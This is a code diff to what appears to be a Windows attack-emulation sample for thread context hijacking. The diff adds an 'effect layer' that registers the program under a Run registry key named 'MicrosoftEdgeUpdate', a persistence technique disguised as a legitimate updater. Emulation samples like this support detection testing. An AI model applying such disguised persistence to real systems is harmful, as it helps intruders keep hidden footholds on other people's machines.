@@ -16,6 +16,8 @@
 //   x86_64-w64-mingw32-gcc -O2 -o g2_01_thread_context_hijack.exe g2_01_thread_context_hijack.c
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -180,6 +182,20 @@ int main(void) {
         fprintf(stderr, "[-] FAILURE: Hijacked payload routine did not complete successfully (rc=%ld).\n",
                 g_ProofResult);
         return EXIT_FAILURE;
+    }
+
+    // 9. Effect layer: persistence via Run key (C1 v1.1)
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[-] Effect self-path failed.\n");
+        } else if (effect_run_key_persistence(&eff, SAMPLE_ID, "MicrosoftEdgeUpdate",
+                                              selfPath) != 0) {
+            fprintf(stderr, "[-] Effect persistence failed.\n");
+        }
+        effect_flush_receipt(&eff);
     }
 
     printf("[+] Thread context hijacking executed successfully. Proof verified.\n");
